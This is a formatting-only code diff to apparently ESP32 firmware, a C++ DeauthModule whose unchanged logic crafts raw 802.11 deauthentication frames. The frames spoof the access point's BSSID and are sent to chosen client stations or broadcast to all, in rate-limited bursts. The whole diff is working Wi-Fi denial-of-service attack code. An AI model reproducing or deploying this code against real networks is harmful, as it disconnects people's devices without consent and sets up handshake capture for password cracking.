@@ -27,19 +27,18 @@ void DeauthModule::begin() {
 
 bool DeauthModule::rateLimitOk() {
     const uint32_t now = millis();
-    if (now - window_start_ms_ >= 60000UL) {
+    if(now - window_start_ms_ >= 60000UL) {
         window_start_ms_ = now;
         window_count_ = 0;
     }
-    if (window_count_ >= PWNA_DEAUTH_MAX_PER_MIN) {
+    if(window_count_ >= PWNA_DEAUTH_MAX_PER_MIN) {
         return false;
     }
     return true;
 }
 
-bool DeauthModule::sendOne(const uint8_t bssid[6], const uint8_t station[6],
-                           uint8_t reason) {
-    if (bssid == nullptr || station == nullptr) {
+bool DeauthModule::sendOne(const uint8_t bssid[6], const uint8_t station[6], uint8_t reason) {
+    if(bssid == nullptr || station == nullptr) {
         return false;
     }
 
@@ -51,9 +50,9 @@ bool DeauthModule::sendOne(const uint8_t bssid[6], const uint8_t station[6],
     frame[1] = 0x00;
     frame[2] = 0x3a;
     frame[3] = 0x01;
-    memcpy(frame + 4, station, 6);  // addr1: destination
-    memcpy(frame + 10, bssid, 6);   // addr2: BSSID / transmitter
-    memcpy(frame + 16, bssid, 6);   // addr3: BSSID
+    memcpy(frame + 4, station, 6); // addr1: destination
+    memcpy(frame + 10, bssid, 6); // addr2: BSSID / transmitter
+    memcpy(frame + 16, bssid, 6); // addr3: BSSID
     frame[22] = 0xf0;
     frame[23] = 0xff;
     frame[24] = reason;
@@ -61,12 +60,11 @@ bool DeauthModule::sendOne(const uint8_t bssid[6], const uint8_t station[6],
 
     attempts_++;
     esp_wifi_set_promiscuous(false);
-    const esp_err_t err =
-        esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
+    const esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
     esp_wifi_set_promiscuous(true);
     last_error_ = static_cast<int>(err);
     last_sta_error_ = 0;
-    if (err != ESP_OK) {
+    if(err != ESP_OK) {
         return false;
     }
 
@@ -77,43 +75,41 @@ bool DeauthModule::sendOne(const uint8_t bssid[6], const uint8_t station[6],
     return true;
 }
 
-bool DeauthModule::send(const uint8_t bssid[6], const uint8_t station[6],
-                        uint8_t reason) {
-    if (!enabled_) {
+bool DeauthModule::send(const uint8_t bssid[6], const uint8_t station[6], uint8_t reason) {
+    if(!enabled_) {
         return false;
     }
-    if (!rateLimitOk()) {
+    if(!rateLimitOk()) {
         return false;
     }
     return sendOne(bssid, station, reason);
 }
 
-uint16_t DeauthModule::sendBurst(const uint8_t bssid[6],
-                                  const uint8_t clients[][6],
-                                  size_t client_count) {
-    if (!enabled_ || bssid == nullptr) {
+uint16_t DeauthModule::sendBurst(
+    const uint8_t bssid[6],
+    const uint8_t clients[][6],
+    size_t client_count) {
+    if(!enabled_ || bssid == nullptr) {
         return 0;
     }
 
     uint16_t sent = 0;
 
-    if (client_count == 0 || clients == nullptr) {
+    if(client_count == 0 || clients == nullptr) {
         // Fallback: broadcast deauth.
-        if (rateLimitOk() && sendOne(bssid, kBroadcastMac, PWNA_DEAUTH_REASON)) {
+        if(rateLimitOk() && sendOne(bssid, kBroadcastMac, PWNA_DEAUTH_REASON)) {
             sent++;
         }
         return sent;
     }
 
     // Send one deauth per client, up to PWNA_DEAUTH_BURST.
-    const size_t limit = client_count < PWNA_DEAUTH_BURST
-                             ? client_count
-                             : PWNA_DEAUTH_BURST;
-    for (size_t i = 0; i < limit; ++i) {
-        if (!rateLimitOk()) {
+    const size_t limit = client_count < PWNA_DEAUTH_BURST ? client_count : PWNA_DEAUTH_BURST;
+    for(size_t i = 0; i < limit; ++i) {
+        if(!rateLimitOk()) {
             break;
         }
-        if (sendOne(bssid, clients[i], PWNA_DEAUTH_REASON)) {
+        if(sendOne(bssid, clients[i], PWNA_DEAUTH_REASON)) {
             sent++;
         }
     }
